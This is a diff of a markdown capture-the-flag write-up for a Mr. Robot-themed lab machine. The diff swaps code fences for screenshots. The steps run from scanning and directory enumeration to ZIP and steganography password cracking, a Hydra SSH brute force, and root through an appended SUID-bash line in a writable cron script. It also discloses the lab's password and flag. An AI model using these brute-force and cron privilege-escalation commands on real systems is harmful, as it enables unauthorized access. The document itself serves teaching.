@@ -75,9 +75,8 @@ The objective was to identify exposed services, discover hidden web directories,
 
 Started with an Nmap scan against the target to identify open ports and running services.
 
-```bash
 nmap 10.10.2.13
-```
+<img width="724" height="418" alt="Screenshot 2026-11-25 112345" src="https://github.com/user-attachments/assets/934aab8d-6d3d-4fc1-b8a4-d1ba38ea0483" />
 
 The scan identified three open TCP ports:
 
@@ -99,9 +98,8 @@ Port 8247 was identified as the primary web application entry point.
 
 Accessed the web server through the browser:
 
-```text
 http://10.10.2.13:8247
-```
+<img width="1280" height="668" alt="Screenshot 2026-11-26 103630" src="https://github.com/user-attachments/assets/2a2a40b1-1a5d-41db-9890-ff1ab67d7ded" />
 
 The webpage displayed the default Apache2 Ubuntu placeholder page.
 
@@ -111,9 +109,8 @@ This confirmed that the HTTP service was accessible, but the main application wa
 
 Performed web directory enumeration to identify hidden directories and files.
 
-```bash
 dirb http://10.10.2.13:8247
-```
+<img width="804" height="426" alt="Screenshot 2026-11-25 112322" src="https://github.com/user-attachments/assets/dc931e2a-94e6-4295-aba4-d75c2afe37c1" />
 
 Important findings:
 
@@ -127,9 +124,8 @@ The `/tracks/` directory was identified as an important location for further inv
 
 Accessed the discovered directory:
 
-```text
 http://10.10.2.13:8247/tracks/
-```
+<img width="1280" height="652" alt="Screenshot 2026-11-26 103731" src="https://github.com/user-attachments/assets/673c4012-96eb-4cbf-9418-13478938edde" />
 
 The directory listing revealed three entries:
 
@@ -138,10 +134,9 @@ The directory listing revealed three entries:
 - `robbots.txt`
 
 Opened the clue1 file and discovered the following message:
+<img width="1280" height="602" alt="Screenshot 2026-11-26 103819" src="https://github.com/user-attachments/assets/abfa364a-71e2-418f-b907-7cba2995694e" />
 
-```text
 Directory names reveal something
-```
 
 This suggested that the directory names contained useful information.
 
@@ -151,15 +146,12 @@ The `mr.robot/` directory became the next target for investigation.
 
 Accessed the directory:
 
-```text
 http://10.10.2.13:8247/tracks/mr.robot/
-```
+<img width="1280" height="644" alt="Screenshot 2026-11-26 103758" src="https://github.com/user-attachments/assets/be267152-8a95-4571-983b-cd11569cf8c4" />
 
 Discovered a password-protected archive:
 
-```text
 characters.zip
-```
 
 The archive contained multiple JPEG images but required a password before extraction.
 
@@ -169,15 +161,12 @@ The archive was downloaded for offline password analysis.
 
 Used Zip2John to extract the password hash from the ZIP archive.
 
-```bash
 zip2john characters.zip > charactershash
-```
+<img width="956" height="158" alt="Screenshot 2026-11-25 112257" src="https://github.com/user-attachments/assets/73fe3ddb-ff56-453f-aec5-128425686362" />
 
 The extracted hash was saved in:
 
-```text
 charactershash
-```
 
 This hash was used for password auditing with John the Ripper.
 
@@ -185,33 +174,26 @@ This hash was used for password auditing with John the Ripper.
 
 Used John the Ripper with the RockYou wordlist:
 
-```bash
 john --wordlist=/usr/share/wordlists/rockyou.txt charactershash
-```
+<img width="724" height="292" alt="Screenshot 2026-11-25 112229" src="https://github.com/user-attachments/assets/f50b0853-3eb2-479a-8fcb-f2da06232ab4" />
 
 Finding:
 
 Successfully recovered the ZIP archive password:
 
-```text
 eternitea
-```
 
 Extracted the archive:
 
-```bash
 unzip characters.zip
-```
 
 The extraction revealed five JPEG images:
 
-```text
 char1.jpeg
 char2.jpeg
 char3.jpeg
 char4.jpeg
 char5.jpeg
-```
 
 These images were investigated for hidden information.
 
@@ -219,9 +201,9 @@ These images were investigated for hidden information.
 
 Inspected the extracted JPEG images using Steghide.
 
-```bash
 steghide info char3.jpeg
-```
+<img width="486" height="192" alt="Screenshot 2026-11-25 112156" src="https://github.com/user-attachments/assets/41bcc0ff-1f6d-4c4a-a5f9-0896b2afec1a" />
+<img width="534" height="170" alt="Screenshot 2026-11-25 112134" src="https://github.com/user-attachments/assets/aa90fcfe-6399-4f03-bfe5-895f7fd5ddc6" />
 
 The investigation identified hidden embedded files in two images:
 
@@ -238,15 +220,12 @@ Used StegSeek to recover the embedded files.
 
 For the third image:
 
-```bash
 stegseek char3.jpeg /usr/share/wordlists/rockyou.txt
-```
 
 For the fifth image:
 
-```bash
 stegseek char5.jpeg /usr/share/wordlists/rockyou.txt
-```
+<img width="490" height="410" alt="Screenshot 2026-11-25 112113" src="https://github.com/user-attachments/assets/53ce07e5-3d26-4412-a58e-7be1c600c78c" />
 
 Finding:
 
@@ -260,31 +239,25 @@ The extracted files contained information useful for credential discovery.
 
 Read the extracted clue file:
 
-```bash
 cat clue
-```
+<img width="1280" height="212" alt="Screenshot 2026-11-25 112038" src="https://github.com/user-attachments/assets/0935891b-64a1-4713-b779-640eb99e6150" />
 
 The message displayed:
 
-```text
 Viewing of images could be helpful.
-```
 
 Next, inspected the extracted data file:
 
-```bash
 cat data
-```
 
 The file contained hexadecimal-encoded information.
 
 Copied the hexadecimal content into CyberChef and decoded it.
+<img width="1280" height="426" alt="Screenshot 2026-11-29 094843" src="https://github.com/user-attachments/assets/137a82c1-3bd8-4723-94d5-334d40623c5c" />
 
 Decoded message:
 
-```text
 I am the user and the last name of my character is the password.
-```
 
 This indicated that the JPEG images contained information about the username and password.
 
@@ -296,9 +269,8 @@ The images were identified as characters from the television series Mr. Robot.
 
 The most important image was:
 
-```text
 char5.jpeg
-```
+<img width="963" height="422" alt="Screenshot 2026-12-15 155501" src="https://github.com/user-attachments/assets/c0ca0889-49d1-44f1-a98e-c1b20cc1479d" />
 
 It displayed Elliot Alderson, played by Rami Malek.
 
@@ -312,10 +284,10 @@ This provided a possible credential pair for SSH authentication.
 ### 12. Custom Wordlist Creation
 
 Created a custom wordlist containing possible password variations based on the discovered character information.
+<img width="310" height="606" alt="Screenshot 2026-11-25 114630" src="https://github.com/user-attachments/assets/17a62bfc-07b1-46a5-a034-084dbdadc15b" />
 
 The wordlist included:
 
-```text
 Alderson
 alderson
 ALDERSON
@@ -327,7 +299,6 @@ elliot alderson
 Elliot Alderson
 robot
 Robot
-```
 
 This wordlist was prepared to test different capitalization and formatting variations.
 
@@ -339,36 +310,30 @@ The target SSH service was running on port 22.
 
 The recovered username was:
 
-```text
 elliot
-```
 
 Hydra was used with the custom wordlist to identify valid SSH credentials in the authorized lab environment.
+<img width="1138" height="560" alt="Screenshot 2026-11-25 114511" src="https://github.com/user-attachments/assets/dd64ef4b-a118-4722-85e2-163d6f15330c" />
 
 Finding:
 
 Successfully identified the valid credentials:
 
-```text
 Username: elliot
 Password: alderson
-```
 
 ### 14. SSH Authentication
 
 Established an SSH connection to the target machine:
 
-```bash
 ssh elliot@10.10.2.13
-```
+<img width="1270" height="522" alt="Screenshot 2026-11-25 114716" src="https://github.com/user-attachments/assets/67c42d84-3993-4153-977d-571c5d804f07" />
 
 Provided the recovered password when prompted.
 
 Successfully obtained SSH access as:
 
-```text
 elliot
-```
 
 This provided initial access to the target system with low-level user privileges.
 
@@ -380,17 +345,14 @@ After obtaining SSH access, investigated the system-wide cron configuration.
 
 Read the system crontab:
 
-```bash
 cat /etc/crontab
-```
+<img width="856" height="356" alt="Screenshot 2026-11-25 124052" src="https://github.com/user-attachments/assets/7948cf37-4cd3-45bf-988a-51439e2ed2ef" />
 
 Finding:
 
 Discovered a scheduled job that executed the following script with root privileges:
 
-```text
 /etc/superuser
-```
 
 The script was executed through the system-wide cron configuration.
 
@@ -402,9 +364,8 @@ This represented a serious privilege escalation vulnerability.
 
 Investigated the permissions of the identified script:
 
-```bash
 ls -l /etc/superuser
-```
+<img width="1148" height="342" alt="Screenshot 2026-11-25 123920" src="https://github.com/user-attachments/assets/413e3a93-c21f-4d26-8476-c6fe9054eeb4" />
 
 Finding:
 
@@ -420,17 +381,15 @@ Modified the writable `/etc/superuser` script to copy the Bash executable into a
 
 The following command demonstrates the operation documented in the lab:
 
-```bash
 echo 'cp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash' >> /etc/superuser
-```
+
 
 Once the scheduled cron job executed the modified script with root privileges, the copied Bash binary received the SUID permission.
 
 Executed the copied Bash binary:
 
-```bash
 /tmp/rootbash -p
-```
+<img width="692" height="72" alt="Screenshot 2026-11-25 125106" src="https://github.com/user-attachments/assets/bdb57a7f-f909-4008-a7d3-964e9b76757b" />
 
 The `-p` option preserves the elevated effective privileges.
 
@@ -444,15 +403,11 @@ Finding:
 
 Verified the effective user identity:
 
-```bash
 whoami
-```
 
 Output:
 
-```text
 root
-```
 
 Successfully obtained root-level access to the Fsociety lab machine.
 
@@ -462,27 +417,20 @@ Successfully obtained root-level access to the Fsociety lab machine.
 
 Navigated to the root user's directory:
 
-```bash
 cd /root
-```
 
 Listed the available files:
 
-```bash
 ls
-```
 
 Retrieved the final flag:
 
-```bash
 cat flag
-```
+<img width="408" height="114" alt="Screenshot 2026-11-25 125127" src="https://github.com/user-attachments/assets/c89fccf0-71cb-4a2b-a3fa-e385f9463ee6" />
 
 **Final Flag:**
 
-```text
 b1b968b37519ad1daa6408188649263d
-```
 
 The final flag was successfully retrieved.
 
